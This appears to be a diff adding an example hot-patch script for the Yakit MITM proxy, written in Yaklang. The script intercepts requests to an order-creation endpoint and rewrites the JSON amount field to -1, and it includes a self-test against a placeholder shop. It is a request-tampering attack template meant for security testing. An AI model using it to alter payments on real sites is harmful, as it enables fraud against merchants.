@@ -1,0 +1,76 @@
+/*
+Example: [request hijack] hijackHTTPRequest - rewrite a JSON field
+Keywords: hijackHTTPRequest, MITM hot patch, JSON field rewrite, forward, drop, business tampering
+Scenario: the front end hardcodes the order amount/discount in JS validation; rewrite the JSON body field with MITM before egress
+Reference: yak-project-public 031 (2025-10-17) full walkthrough of the MITM hot patch, scenario one
+
+Signature: hijackHTTPRequest(isHttps, url, req, forward, drop)
+  - forward(req): release the (possibly rewritten) request outbound — you must call it or the request hangs
+  - drop():       discard the request outright
+Note: even when the target does not match, still forward(original req) so other traffic and later plugins keep processing
+*/
+
+// ===== HOT PATCH TEMPLATE START =====
+TARGET_PATH = "/api/order/create"
+FIELD_NAME = "amount"
+NEW_VALUE = -1
+
+// rewrite the given field in the JSON body
+// keyword: poc.GetHTTPPacketBody, json.loads, poc.ReplaceHTTPPacketBody
+modifyJSONField = func(req) {
+    body = poc.GetHTTPPacketBody(req)
+    if len(body) == 0 {
+        return req
+    }
+    params = json.loads(string(body))
+    if params == nil || !(FIELD_NAME in params) {
+        return req
+    }
+    params[FIELD_NAME] = NEW_VALUE
+    newBody = json.dumps(params, json.withIndent(""))
+    return poc.ReplaceHTTPPacketBody(req, newBody)
+}
+
+// MITM request hijack hook
+// keyword: hijackHTTPRequest, str.Contains, forward
+hijackHTTPRequest = func(isHttps, url, req, forward, drop) {
+    if !str.Contains(url, TARGET_PATH) {
+        forward(req)
+        return
+    }
+    forward(modifyJSONField(req))
+}
+
+/*
+========== self-test block (YAK_MAIN guard) ==========
+- running from the yak command line: YAK_MAIN = true, runSelfTest() executes
+- loaded as a yakit MITM hot patch: YAK_MAIN = false, the self-test block does not run, only hooks are registered
+*/
+func runSelfTest() {
+    log.info("start hijack request modify json self test")
+
+    targetReq = sprintf("POST %s HTTP/1.1\r\nHost: shop.example.com\r\nContent-Type: application/json\r\n\r\n{\"amount\":100,\"product_id\":42}", TARGET_PATH)
+
+    captured = {"req": []byte(""), "dropped": false}
+    forward = func(b) { captured["req"] = b }
+    drop = func() { captured["dropped"] = true }
+
+    hijackHTTPRequest(false, "http://shop.example.com"+TARGET_PATH, []byte(targetReq), forward, drop)
+    assert !captured["dropped"], "target should not be dropped"
+    newParams = json.loads(string(poc.GetHTTPPacketBody(captured["req"])))
+    assert int(newParams.amount) == NEW_VALUE, "amount should be rewritten to NEW_VALUE"
+    assert int(newParams.product_id) == 42, "other fields should remain unchanged"
+    log.info("forwarded body: " + string(poc.GetHTTPPacketBody(captured["req"])))
+
+    otherReq := []byte("GET /api/healthz HTTP/1.1\r\nHost: shop.example.com\r\n\r\n")
+    captured["req"] = []byte("")
+    hijackHTTPRequest(false, "http://shop.example.com/api/healthz", otherReq, forward, drop)
+    assert string(captured["req"]) == string(otherReq), "non-target req should be forwarded unchanged"
+
+    log.info("hijack request modify json self test passed")
+}
+
+if YAK_MAIN {
+    runSelfTest()
+}
+// ===== HOT PATCH TEMPLATE END =====
